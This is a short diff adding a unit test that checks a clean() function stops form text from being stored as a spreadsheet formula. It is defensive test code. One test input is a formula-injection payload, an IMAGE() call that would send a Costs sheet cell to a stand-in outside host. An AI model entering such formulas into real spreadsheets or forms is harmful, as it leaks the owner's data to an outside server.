@@ -277,3 +277,10 @@ test('staff: you let them in, they run the steps, the price question comes to yo
     assert.equal(sentTo(77).length, 0); // removed: ignored
   } finally { global.fetch = saved; }
 });
+
+test('clean() stops form text becoming a Sheet formula', () => {
+  assert.equal(A.clean('=IMAGE("https://x.test/?"&Costs!A1)'), 'IMAGE("https://x.test/?"&Costs!A1)');
+  assert.equal(A.clean(' +cmd'), 'cmd');
+  assert.equal(A.clean('@SUM(1)'), 'SUM(1)');
+  assert.equal(A.clean('Tunde Bakare'), 'Tunde Bakare');
+});
